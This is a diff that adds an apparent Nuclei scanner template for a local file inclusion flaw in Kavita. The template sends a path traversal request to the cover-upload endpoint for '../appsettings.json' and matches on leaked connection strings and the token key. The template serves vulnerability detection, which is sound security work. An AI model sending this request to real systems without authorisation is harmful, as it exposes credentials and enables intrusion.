@@ -1,0 +1,25 @@
+id: kavita-lfi
+info:
+  name: Kavita - Local File Inclusion
+  severity: high
+  tags:
+  - kavita
+  - lfi
+  - huntr
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/image/cover-upload?filename=../appsettings.json'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"ConnectionStrings":'
+    - '"Path":'
+    - '"TokenKey":'
+  - type: status
+    status:
+    - 200
